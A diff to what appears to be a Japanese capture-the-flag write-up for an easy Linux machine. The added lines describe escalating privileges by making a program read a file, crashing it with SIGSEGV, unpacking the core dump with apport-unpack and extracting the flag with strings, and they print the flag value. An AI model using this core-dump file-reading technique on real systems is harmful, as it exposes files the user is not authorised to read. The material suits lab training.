@@ -3,7 +3,11 @@
 - EASY
 - Linux
 
+curlを使って、WebAPIを叩きながら、サーバへの足掛かりを探す問題。
 
+権限昇格するために、プログラムにファイルを読み込ませ、
+意図的にSIGSEGVシグナルでcoreを吐かせて、
+stringsコマンドでフラグをゲットする手法だった。
 
 ## port scan
 
@@ -239,4 +243,10 @@ Save results a file? [y/N]: Segmentation fault (core dumped)
 
 ```text
 $ apport-unpack /var/crash/_opt_count.1000.crash  /tmp/core
+$ cd /tmp/core
+$ ls
+Architecture  Date           ExecutablePath       _LogindSession  ProcCmdline  ProcEnviron  ProcStatus  Uname
+CoreDump      DistroRelease  ExecutableTimestamp  ProblemType     ProcCwd      ProcMaps     Signal      UserGroups
+$ strings CoreDump
+c7809a1ce527696960d1c035ea212233
 ```
